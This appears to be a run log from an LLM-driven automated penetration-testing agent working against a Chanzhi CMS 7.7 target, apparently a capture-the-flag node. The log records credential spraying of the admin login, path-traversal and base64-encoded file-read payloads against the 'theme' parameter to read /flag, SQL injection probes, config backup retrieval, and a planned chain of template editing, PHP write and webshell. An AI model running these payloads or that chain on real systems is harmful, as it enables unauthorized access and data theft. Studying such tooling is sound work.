+2026-12-07 09:00:34,967 [INFO] 01:00:34 [info     ] finding_recorded               confidence=L3 fid=F-9cfcd6bd status=CANDIDATE verdict=CANDIDATE vuln_type=SQL注入
+2026-12-07 09:00:34,969 [INFO] 01:00:34 [info     ] auth_session_login_unconfirmed location= session=admin status=200 url='http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login'
+2026-12-07 09:00:34,985 [INFO] 01:00:34 [info     ] reflector_start                result_count=7
+2026-12-07 09:00:36,457 [INFO] HTTP Request: POST https://api.deepseek.com/v1/chat/completions "HTTP/1.1 200 OK"
+2026-12-07 09:00:42,993 [INFO] 01:00:42 [info     ] consent_answer_recorded        cap=900 klass=brute qid=Q1 session_id=flow1207085825 status=approved
+2026-12-07 09:00:42,995 [INFO] 01:00:42 [info     ] answer_injected                qid=Q1 session_id=flow1207085825
+2026-12-07 09:00:42,995 [INFO] 01:00:42 [info     ] consent_answer_deferred        qid=Q1 session_id=flow1207085825
+2026-12-07 09:00:45,387 [INFO] 01:00:45 [info     ] answer_facts_extracted         cookies=0 cookies_injected=0 credentials=1 params=0 qid=Q2 session_id=flow1207085825 urls=0
+2026-12-07 09:00:45,390 [INFO] 01:00:45 [info     ] answer_injected                qid=Q2 session_id=flow1207085825
+2026-12-07 09:00:46,774 [INFO] 01:00:46 [info     ] llm_usage                      cache_hit_tok=1024 fast=True head='你是一名严谨的渗透测试工程师，深度分析本轮测试结果，提取有价值的发现。 ' in_tok=6298 model=deepseek-flash out_tok=2084 prompt_chars=16134 reasoning_tok=0 resp_chars=4945
+2026-12-07 09:00:46,791 [INFO] 01:00:46 [info     ] route_stats                    dead=0 gain=22 grammars=5 zero_streak=0
+2026-12-07 09:00:46,793 [INFO] 01:00:46 [info     ] round_streak                   chains=3 confirmed=0 needs_evidence=False no_finding_streak=1 open_scenarios=4 pending_cases=18 round=0 routes=36 suspected=0 tasks=7 unproductive_streak=1
+2026-12-07 09:00:48,003 [INFO] HTTP Request: POST https://api.deepseek.com/v1/chat/completions "HTTP/1.1 200 OK"
+2026-12-07 09:00:49,292 [INFO] 01:00:49 [info     ] llm_usage                      cache_hit_tok=0 fast=True head='从以下成功的工具执行中提取可复用的 STE（Strategy-Tacti' in_tok=443 model=deepseek-flash out_tok=207 prompt_chars=1024 reasoning_tok=0 resp_chars=471
+2026-12-07 09:00:49,297 [INFO] 01:00:49 [info     ] knowledge_saved_fallback       category=experience doc_id=2ef45daa-760c-4aab-9e0c-e2e0362d2d40 title=在渗透测试中，通过对比软404基线来确认目标页面的真实存在，并提取表单字段与隐藏参数，为后续攻击做准备。
+2026-12-07 09:00:49,311 [INFO] 01:00:49 [info     ] interaction_pause_requested    pause_count=0 qids=['Q1', 'Q2'] round=1
+2026-12-07 09:00:49,341 [INFO] 01:00:49 [info     ] interaction_pause_waiting      pause_count=1 qids=['Q1', 'Q2'] round=1
+2026-12-07 09:00:49,341 [INFO] 01:00:49 [info     ] interaction_pause_opened       questions=2 session_id=flow1207085825 timeout=1800.0
+2026-12-07 09:00:49,342 [INFO] 01:00:49 [info     ] interaction_answer_replayed    qid=Q1 session_id=flow1207085825
+2026-12-07 09:00:49,342 [INFO] 01:00:49 [info     ] interaction_answer_delivered   answer_chars=11 qid=Q1 session_id=flow1207085825
+2026-12-07 09:00:49,343 [INFO] 01:00:49 [info     ] interaction_answer_facts       cookies=0 credentials=0 qid=Q1
+2026-12-07 09:00:49,345 [INFO] 01:00:49 [info     ] blockers_resolved              count=1 open=1 qid=Q1
+2026-12-07 09:00:49,346 [INFO] 01:00:49 [info     ] interaction_resumed            answer_chars=11 qid=Q1 round=1
+2026-12-07 09:00:49,352 [INFO] 01:00:49 [info     ] planner_start                  round=2
+2026-12-07 09:00:49,360 [INFO] 01:00:49 [info     ] planner_surface_facts          forms=2 real=35 round=1 routes=64 soft=0
+2026-12-07 09:00:49,650 [INFO] 01:00:49 [info     ] skill_blocks_injected          blocks=['web-leak.md#sec3', 'web-traversal.md#sec4'] round=1
+2026-12-07 09:00:49,684 [INFO] 01:00:49 [info     ] baseline_matrix_hint           chars=524 scenarios=4 with_matrix=4
+2026-12-07 09:00:49,687 [INFO] 01:00:49 [info     ] consent_resolved               cap=900 klass=brute note='用户允许弱口令/字典爆破（上限 900 次）' qid=Q1 status=approved
+2026-12-07 09:00:49,688 [INFO] 01:00:49 [info     ] consent_synced                 states={'brute': 'approved'}
+2026-12-07 09:00:49,690 [INFO] 01:00:49 [info     ] planner_focus                  blocked_at=管理员会话 blocked_satisfied=False chain_id=chain-1 chain_name=chain-1 exhausted=False next_kind=other next_node=后台登录入口 over_budget=False progress=0.0 round=1 round_budget=3 rounds_spent=0 score=0.0 stuck_rounds=0 tried_already=False
+2026-12-07 09:00:49,692 [INFO] 01:00:49 [info     ] planner_knowledge_binding      bound=2 chars=666
+2026-12-07 09:00:49,693 [INFO] 01:00:49 [info     ] planner_facts_hint             chars=1200 total=15
+2026-12-07 09:00:49,699 [INFO] 01:00:49 [info     ] planner_skills_hint            chars=311 hits=['confirm-session', 'enumerate-actions', 'confirm-idor']
+2026-12-07 09:00:49,700 [INFO] 01:00:49 [info     ] planner_hint_sizes             asset_panel=1765 baseline_matrix=524 blockers=141 chain_notes=473 chain_view=737 consent=296 ctf_payloads=1017 cwe_patterns=241 domain=119 facts=1200 focus=283 js_intel=1100 kb_payloads=532 knowledge_binding=666 next_hops=390 param_hunt=302 questions_view=907 route_grammar=171 scan_seeds=3739 scenario_payload=680 scenarios_view=691 scope=305 skill_payloads=1441 skills=311 steering=639 surface_facts=2800 surface_skeleton=487 threat_model=1040
+2026-12-07 09:00:49,701 [INFO] 01:00:49 [info     ] planner_hints_budget           after=14351 before=22997 budget=14351 dropped=['scenario_payload', 'surface_skeleton', 'scan_seeds', 'next_hops', 'skill_payloads', 'kb_payloads', 'ctf_payloads', 'domain', 'cwe_patterns'] expanded=True trimmed=[]
+2026-12-07 09:00:50,913 [INFO] HTTP Request: POST https://api.deepseek.com/v1/chat/completions "HTTP/1.1 200 OK"
+2026-12-07 09:01:03,420 [INFO] 01:01:03 [info     ] llm_usage                      cache_hit_tok=4864 fast=False head='你是一名安全评估工程师，对授权目标执行安全合规性检查。全程只输出 JSO' in_tok=16031 model=deepseek-flash out_tok=2907 prompt_chars=34049 reasoning_tok=0 resp_chars=7792
+2026-12-07 09:01:03,423 [INFO] 01:01:03 [info     ] cred_probe_injected            max_attempts=900 mode=large product='chanzhi (蝉知企业门户)' target='http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login&referer=L2FkbWluLnBocA=='
+2026-12-07 09:01:03,424 [INFO] 01:01:03 [info     ] target_brief_updated           chain='后台入口确认 → cred_spray 拿 admin → 模板编辑写 PHP → webshell 读 flag' product='chanzhi (蝉知企业门户)' status=testing version=7.7
+2026-12-07 09:01:03,426 [INFO] 01:01:03 [info     ] scenarios_applied              downgraded=0 fallback=0 llm=5 round=2 total=5
+2026-12-07 09:01:03,427 [INFO] 01:01:03 [info     ] chains_applied                 accepted=1 deferred=0 downgraded=1 product='chanzhi (蝉知企业门户)' rejected=0 round=2 total=3
+2026-12-07 09:01:03,427 [INFO] 01:01:03 [info     ] skill_block_usage              blocks=['web-leak.md#sec3', 'web-traversal.md#sec4'] hit_rate=0.0 injected=2 total_injected=5 total_used=0 used=0
+2026-12-07 09:01:03,428 [INFO] 01:01:03 [info     ] test_plan_patched              added=0 cases=18 round=2 updated=12
+2026-12-07 09:01:03,453 [INFO] 01:01:03 [info     ] executor_start                 task_count=9
+2026-12-07 09:01:03,455 [INFO] 01:01:03 [info     ] param_hunt_injected            accepted=0 budget=24 count=6 session= used_total=6
+2026-12-07 09:01:03,456 [INFO] 01:01:03 [info     ] executor_focus                 blocked_at=管理员会话 blocked_satisfied=False chain_id=chain-1 chain_name=chain-1 exhausted=False next_kind=other next_node=后台登录入口 over_budget=False progress=0.0 round=1 round_budget=3 rounds_spent=1 score=0.0 stuck_rounds=1 tried_already=False
+2026-12-07 09:01:03,460 [INFO] 01:01:03 [info     ] coverage_repeat_skipped        key=/index.php?m tries=3
+2026-12-07 09:01:03,461 [INFO] 01:01:03 [info     ] coverage_repeat_skipped        key=/index.php?m tries=3
+2026-12-07 09:01:03,461 [INFO] 01:01:03 [info     ] coverage_repeat_skipped        key=/index.php?m tries=3
+2026-12-07 09:01:03,461 [INFO] 01:01:03 [info     ] coverage_repeat_skipped        key=/index.php?m tries=3
+2026-12-07 09:01:03,462 [INFO] 01:01:03 [info     ] coverage_repeat_skipped        key=/index.php?m tries=3
+2026-12-07 09:01:03,468 [INFO] 01:01:03 [info     ] coverage_repeat_skipped        key=/admin.php?m tries=3
+2026-12-07 09:01:03,472 [INFO] 01:01:03 [info     ] coverage_repeat_skipped        key=/index.php?m tries=4
+2026-12-07 09:01:03,472 [INFO] 01:01:03 [info     ] coverage_repeat_skipped        key=/admin.php?m tries=3
+2026-12-07 09:01:03,475 [INFO] 01:01:03 [info     ] coverage_repeat_skipped        key=/index.php?m tries=4
+2026-12-07 09:01:03,650 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login&referer=L2FkbWluLnBocA== "HTTP/1.1 200 OK"
+2026-12-07 09:01:03,792 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=page&f=view&pageID=2&page=/flag "HTTP/1.1 200 OK"
+2026-12-07 09:01:03,799 [INFO] 01:01:03 [info     ] raw_output_saved               chars=9820 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\http_request_1796605263798_e322f563.json tool=http_request truncated=False
+2026-12-07 09:01:03,800 [INFO] 01:01:03 [info     ] Tool executed successfully     execution_time=0.32101988792419434 tool=http_request
+INFO:     127.0.0.1:6582 - "WebSocket /ws/flow1207085825" [accepted]
+INFO:     connection open
+2026-12-07 09:01:04,016 [INFO] 01:01:04 [info     ] ws_connected                   session_id=flow1207085825
+2026-12-07 09:01:04,046 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/data/config/chanzhi.php.bak "HTTP/1.1 200 OK"
+2026-12-07 09:01:04,052 [INFO] 01:01:04 [info     ] raw_output_saved               chars=9770 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\http_request_1796605264051_87d674d3.json tool=http_request truncated=False
+2026-12-07 09:01:04,052 [INFO] 01:01:04 [info     ] Tool executed successfully     execution_time=0.2448892593383789 tool=http_request
+2026-12-07 09:01:04,200 [INFO] 01:01:04 [info     ] ws_disconnected                session_id=flow1207085825
+2026-12-07 09:01:04,253 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/theme/default/default/chanzhi.all.admin.css?v=7.7 "HTTP/1.1 200 OK"
+2026-12-07 09:01:05,063 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/js/chanzhi.all.admin.js?v=7.7 "HTTP/1.1 200 OK"
+2026-12-07 09:01:05,172 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/favicon.ico "HTTP/1.1 200 OK"
+2026-12-07 09:01:05,390 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/__surface_probe_807970_0 "HTTP/1.1 200 OK"
+2026-12-07 09:01:05,622 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/__surface_probe_807970_1 "HTTP/1.1 200 OK"
+2026-12-07 09:01:05,732 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=admin&f=login "HTTP/1.1 200 OK"
+2026-12-07 09:01:05,923 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=rss&f=index "HTTP/1.1 200 OK"
+2026-12-07 09:01:05,944 [INFO] 01:01:05 [info     ] cred_spray_login_siblings      extra=['http://node4.anna.nssnode.cn:21417/index.php?m=admin&f=login']
+2026-12-07 09:01:07,991 [INFO] 01:01:07 [info     ] consent_answer_recorded        cap=900 klass=brute qid=Q1 session_id=flow1207085825 status=approved
+2026-12-07 09:01:07,996 [INFO] 01:01:07 [info     ] answer_injected                qid=Q1 session_id=flow1207085825
+2026-12-07 09:01:07,996 [INFO] 01:01:07 [info     ] consent_answer_deferred        qid=Q1 session_id=flow1207085825
+2026-12-07 09:01:10,365 [INFO] 01:01:10 [info     ] answer_facts_extracted         cookies=0 cookies_injected=0 credentials=1 params=0 qid=Q2 session_id=flow1207085825 urls=0
+2026-12-07 09:01:10,366 [INFO] 01:01:10 [info     ] answer_injected                qid=Q2 session_id=flow1207085825
+2026-12-07 09:01:13,506 [INFO] 01:01:13 [info     ] cred_spray_replay_unreachable_fallback attempts=3 url='http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login'
+2026-12-07 09:01:13,703 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login "HTTP/1.1 200 OK"
+2026-12-07 09:01:13,850 [INFO] HTTP Request: POST http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login "HTTP/1.1 200 OK"
+2026-12-07 09:01:14,283 [INFO] HTTP Request: POST http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login "HTTP/1.1 301 Moved Permanently"
+2026-12-07 09:01:14,501 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=admin&f=index "HTTP/1.1 200 OK"
+2026-12-07 09:01:14,706 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login "HTTP/1.1 302 Moved Temporarily"
+2026-12-07 09:01:14,876 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=admin&f=index "HTTP/1.1 200 OK"
+2026-12-07 09:01:14,883 [WARNING] 01:01:14 [warning  ] login_session_failed           error='Multiple cookies exist with name=adminsid'
+2026-12-07 09:01:14,885 [INFO] 01:01:14 [info     ] cred_spray_login_rejected      reason=error session=auth url='http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login'
+2026-12-07 09:01:14,888 [INFO] 01:01:14 [info     ] raw_output_saved               chars=2387 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\cred_spray_1796605274887_9daf4034.json tool=cred_spray truncated=False
+2026-12-07 09:01:14,888 [INFO] 01:01:14 [info     ] Tool executed successfully     execution_time=11.407916784286499 tool=cred_spray
+2026-12-07 09:01:14,888 [INFO] 01:01:14 [info     ] cred_spray_found               session=auth url='http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login' user=admin
+2026-12-07 09:01:14,890 [INFO] 01:01:14 [info     ] auth_session_optimistic        session=auth
+2026-12-07 09:01:14,890 [INFO] 01:01:14 [info     ] chain_advanced_by_credentials  chains=['chain-1']
+2026-12-07 09:01:15,061 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme "HTTP/1.1 200 OK"
+2026-12-07 09:01:15,063 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login "HTTP/1.1 200 OK"
+2026-12-07 09:01:15,237 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=admin&f=index "HTTP/1.1 200 OK"
+2026-12-07 09:01:15,401 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme "HTTP/1.1 200 OK"
+2026-12-07 09:01:15,571 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=/flag "HTTP/1.1 200 OK"
+2026-12-07 09:01:15,666 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/theme/default/default/chanzhi.all.admin.css?v=7.7 "HTTP/1.1 200 OK"
+2026-12-07 09:01:15,726 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=%252Fflag "HTTP/1.1 200 OK"
+2026-12-07 09:01:15,893 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=L2ZsYWc "HTTP/1.1 200 OK"
+2026-12-07 09:01:16,051 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=L2ZsYWc%3D "HTTP/1.1 200 OK"
+2026-12-07 09:01:16,199 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=../../../../flag "HTTP/1.1 200 OK"
+2026-12-07 09:01:16,342 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=flag "HTTP/1.1 200 OK"
+2026-12-07 09:01:16,347 [INFO] 01:01:16 [info     ] response_diff_done             artifacts=1 baseline=200/0 param=theme url='http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme' variants=6 verdict=hit
+2026-12-07 09:01:16,348 [INFO] 01:01:16 [info     ] confirm_done                   param=theme precondition=- url='http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=L2ZsYWc' verdict=confirmed vuln_type=任意文件读取
+2026-12-07 09:01:16,348 [INFO] 01:01:16 [info     ] post_auth_probe_exec           param=theme url='http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme' verdict=confirmed
+2026-12-07 09:01:16,401 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/js/chanzhi.all.admin.js?v=7.7 "HTTP/1.1 200 OK"
+2026-12-07 09:01:16,500 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme "HTTP/1.1 200 OK"
+2026-12-07 09:01:16,540 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/favicon.ico "HTTP/1.1 200 OK"
+2026-12-07 09:01:16,627 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme "HTTP/1.1 200 OK"
+2026-12-07 09:01:16,755 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=/flag "HTTP/1.1 200 OK"
+2026-12-07 09:01:16,793 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/__surface_probe_819337_0 "HTTP/1.1 200 OK"
+2026-12-07 09:01:16,938 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=%252Fflag "HTTP/1.1 200 OK"
+2026-12-07 09:01:17,110 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=L2ZsYWc "HTTP/1.1 200 OK"
+2026-12-07 09:01:17,115 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/__surface_probe_819337_1 "HTTP/1.1 200 OK"
+2026-12-07 09:01:17,306 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=L2ZsYWc%3D "HTTP/1.1 200 OK"
+2026-12-07 09:01:17,307 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=admin&f=login "HTTP/1.1 200 OK"
+2026-12-07 09:01:17,519 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=../../../../flag "HTTP/1.1 200 OK"
+2026-12-07 09:01:17,543 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=rss&f=index "HTTP/1.1 200 OK"
+2026-12-07 09:01:17,549 [INFO] 01:01:17 [info     ] cred_spray_login_siblings      extra=['http://node4.anna.nssnode.cn:21417/index.php?m=admin&f=login']
+2026-12-07 09:01:17,652 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=flag "HTTP/1.1 200 OK"
+2026-12-07 09:01:17,656 [INFO] 01:01:17 [info     ] response_diff_done             artifacts=0 baseline=200/227 param=theme url='http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme' variants=6 verdict=different
+2026-12-07 09:01:17,656 [INFO] 01:01:17 [info     ] confirm_done                   param=theme precondition=- url='http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme' verdict=inconclusive vuln_type=任意文件读取
+2026-12-07 09:01:17,659 [INFO] 01:01:17 [info     ] raw_output_saved               chars=4128 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\confirm_file_read_1796605277658_0e1312e5.json tool=confirm_file_read truncated=False
+2026-12-07 09:01:17,660 [INFO] 01:01:17 [info     ] Tool executed successfully     execution_time=1.3071832656860352 tool=confirm_file_read
+2026-12-07 09:01:17,660 [INFO] 01:01:17 [info     ] redblue_adjudicated            fid=F-f21a78f7 reason=red_inconclusive verdict=INCONCLUSIVE
+2026-12-07 09:01:18,021 [INFO] 01:01:18 [info     ] cred_spray_via_replay          attempts=1 found=True url='http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login'
+2026-12-07 09:01:18,024 [INFO] 01:01:18 [info     ] cred_spray_replay_session_saved session=cred_spray set=1
+2026-12-07 09:01:18,160 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login "HTTP/1.1 200 OK"
+2026-12-07 09:01:18,454 [INFO] HTTP Request: POST http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login "HTTP/1.1 200 OK"
+2026-12-07 09:01:18,634 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login "HTTP/1.1 200 OK"
+2026-12-07 09:01:18,807 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login "HTTP/1.1 200 OK"
+2026-12-07 09:01:18,814 [INFO] 01:01:18 [info     ] cred_spray_login_rejected      reason=landing_is_login_page session=cred_spray url='http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login'
+2026-12-07 09:01:18,820 [INFO] 01:01:18 [info     ] raw_output_saved               chars=2664 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\cred_spray_1796605278818_59aa7aeb.json tool=cred_spray truncated=False
+2026-12-07 09:01:18,829 [INFO] 01:01:18 [info     ] Tool executed successfully     execution_time=3.9379210472106934 tool=cred_spray
+2026-12-07 09:01:18,832 [INFO] 01:01:18 [info     ] cred_spray_found               session=cred_spray url='http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login' user=admin
+2026-12-07 09:01:18,833 [INFO] 01:01:18 [info     ] blockers_resolved              count=1 open=0 qid=Q2
+2026-12-07 09:01:18,836 [INFO] 01:01:18 [info     ] credential_question_autoclosed credential_ask=True qid=Q2
+2026-12-07 09:01:18,838 [INFO] 01:01:18 [info     ] cred_questions_closed_on_hit   closed=1
+2026-12-07 09:01:18,886 [INFO] HTTP Request: POST https://api.deepseek.com/v1/chat/completions "HTTP/1.1 200 OK"
+2026-12-07 09:01:18,959 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/data "HTTP/1.1 301 Moved Permanently"
+2026-12-07 09:01:18,996 [INFO] 01:01:18 [info     ] auth_session_from_cred_spray   session=cred_spray user=admin
+2026-12-07 09:01:19,034 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=search&f=index&words=test "HTTP/1.1 200 OK"
+2026-12-07 09:01:19,096 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/data "HTTP/1.1 301 Moved Permanently"
+2026-12-07 09:01:19,183 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=search&f=index&words=%27+AND+%271%27%3D%271 "HTTP/1.1 200 OK"
+2026-12-07 09:01:19,363 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=search&f=index&words=%27+AND+%271%27%3D%272 "HTTP/1.1 200 OK"
+2026-12-07 09:01:19,483 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=search&f=index&words=1+AND+1%3D1 "HTTP/1.1 200 OK"
+2026-12-07 09:01:19,672 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=search&f=index&words=1+AND+1%3D2 "HTTP/1.1 200 OK"
+2026-12-07 09:01:19,788 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=search&f=index&words=%27+OR+%271%27%3D%271 "HTTP/1.1 200 OK"
+2026-12-07 09:01:19,983 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=search&f=index&words=%27+OR+%271%27%3D%272 "HTTP/1.1 200 OK"
+2026-12-07 09:01:19,988 [INFO] 01:01:19 [info     ] confirm_done                   param=words precondition=- url='http://node4.anna.nssnode.cn:21417/index.php?m=search&f=index&words=test' verdict=refuted vuln_type=SQL注入
+2026-12-07 09:01:19,990 [INFO] 01:01:19 [info     ] raw_output_saved               chars=1037 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\confirm_sqli_1796605279989_63147c49.json tool=confirm_sqli truncated=False
+2026-12-07 09:01:19,991 [INFO] 01:01:19 [info     ] Tool executed successfully     execution_time=1.1426951885223389 tool=confirm_sqli
+2026-12-07 09:01:20,121 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login "HTTP/1.1 302 Moved Temporarily"
+2026-12-07 09:01:20,330 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=admin&f=index "HTTP/1.1 200 OK"
+2026-12-07 09:01:20,342 [INFO] 01:01:20 [info     ] raw_output_saved               chars=753 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\enumerate_actions_1796605280341_3e2d6099.json tool=enumerate_actions truncated=False
+2026-12-07 09:01:20,343 [INFO] 01:01:20 [info     ] Tool executed successfully     execution_time=0.35210371017456055 tool=enumerate_actions
+2026-12-07 09:01:20,683 [INFO] 01:01:20 [info     ] llm_usage                      cache_hit_tok=0 fast=True head='你是一名对抗式**证伪者**（Red-Team Refuter）。你的唯' in_tok=1927 model=deepseek-flash out_tok=248 prompt_chars=4051 reasoning_tok=0 resp_chars=500
+2026-12-07 09:01:20,684 [INFO] 01:01:20 [info     ] refuter_two_stage_short_circuit paths=3 rebuttal="payload 是 base64 编码的 '/flag'，但响应只是回显了 flag 内容，无法证明 theme 参数被当作文件路径读取——更可能是应用把 theme 值 base64 解码后直接返回/渲染，而非任意文件读取；且原始输出中没"
+2026-12-07 09:01:20,685 [INFO] 01:01:20 [info     ] refuter_majority_vote          collected=1 inconclusive=0 paths=3 refuted=1 survived=0 verdict=REFUTED
+2026-12-07 09:01:20,686 [WARNING] 01:01:20 [warning  ] llm_refute_overridden_by_artifact fid=F-f21a78f7 rebuttal="payload 是 base64 编码的 '/flag'，但响应只是回显了 flag 内容，无法证明 theme 参数被当作文件路径读取——更可能是应用把 theme 值 base64 解码后直接返回/渲染，而非任意文件读取；且原始输出中没"
+2026-12-07 09:01:20,686 [INFO] 01:01:20 [info     ] llm_refute_verdict             fid=F-f21a78f7 verdict=INCONCLUSIVE
+2026-12-07 09:01:20,686 [INFO] 01:01:20 [info     ] finding_recorded               confidence=L2 fid=F-f21a78f7 status=SURVIVED verdict=SURVIVED vuln_type=任意文件读取
+2026-12-07 09:01:21,396 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn/data/ "HTTP/1.1 502 Bad Gateway"
+2026-12-07 09:01:21,432 [INFO] 01:01:21 [info     ] proxy_page_detected            reason='品牌词 caido + HTTP 502；Caido 记录的真实响应是 301/394B' status=502 url=http://node4.anna.nssnode.cn:21417/data verdict=proxy_shadow
+2026-12-07 09:01:21,433 [INFO] 01:01:21 [info     ] executor_lanes_done            lanes={'http': 2, 'stateful': 4} wave_size=6
+2026-12-07 09:01:21,625 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme "HTTP/1.1 200 OK"
+2026-12-07 09:01:21,822 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=admin&f=index "HTTP/1.1 200 OK"
+2026-12-07 09:01:21,946 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme "HTTP/1.1 200 OK"
+2026-12-07 09:01:22,144 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=/flag "HTTP/1.1 200 OK"
+2026-12-07 09:01:22,299 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=%252Fflag "HTTP/1.1 200 OK"
+2026-12-07 09:01:22,435 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=L2ZsYWc "HTTP/1.1 200 OK"
+2026-12-07 09:01:22,590 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=L2ZsYWc%3D "HTTP/1.1 200 OK"
+2026-12-07 09:01:22,751 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=../../../../flag "HTTP/1.1 200 OK"
+2026-12-07 09:01:22,929 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=flag "HTTP/1.1 200 OK"
